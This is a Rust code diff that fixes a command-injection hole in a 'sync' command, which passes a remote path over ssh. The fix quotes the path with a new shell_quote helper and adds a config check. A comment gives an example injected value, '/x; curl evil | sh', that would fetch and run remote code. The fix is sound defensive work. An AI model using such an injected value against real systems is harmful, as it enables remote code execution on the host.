@@ -832,6 +832,8 @@ fn cmd_sync(folder: &std::path::Path, message: Option<&str>) -> Result<(), MdqlE
         MdqlError::General("No 'sync' section in _mdql.md".into())
     })?;
 
+    sync.check()?;
+
     let repo_root = find_git_root(folder)?;
     let repo = repo_root.to_string_lossy();
 
@@ -863,7 +865,9 @@ fn cmd_sync(folder: &std::path::Path, message: Option<&str>) -> Result<(), MdqlE
         ssh_args.push(&key_flag);
     }
     ssh_args.push(&sync.remote_host);
-    let pull_cmd = format!("cd {} && git pull", sync.remote_path);
+    // The remote login shell parses this string, so the path has to be quoted
+    // or a remote_path of `/x; curl evil | sh` runs on the sync host.
+    let pull_cmd = format!("cd {} && git pull", shell_quote(&sync.remote_path));
     ssh_args.push(&pull_cmd);
 
     run_cmd("ssh", &ssh_args)?;
@@ -886,6 +890,11 @@ fn find_git_root(start: &std::path::Path) -> Result<PathBuf, MdqlError> {
             return Err(MdqlError::General("Not inside a git repository".into()));
         }
     }
+}
+
+/// Wrap a string so a POSIX shell reads it as one literal word.
+fn shell_quote(s: &str) -> String {
+    format!("'{}'", s.replace('\'', "'\\''"))
 }
 
 fn run_cmd(program: &str, args: &[&str]) -> Result<(), MdqlError> {
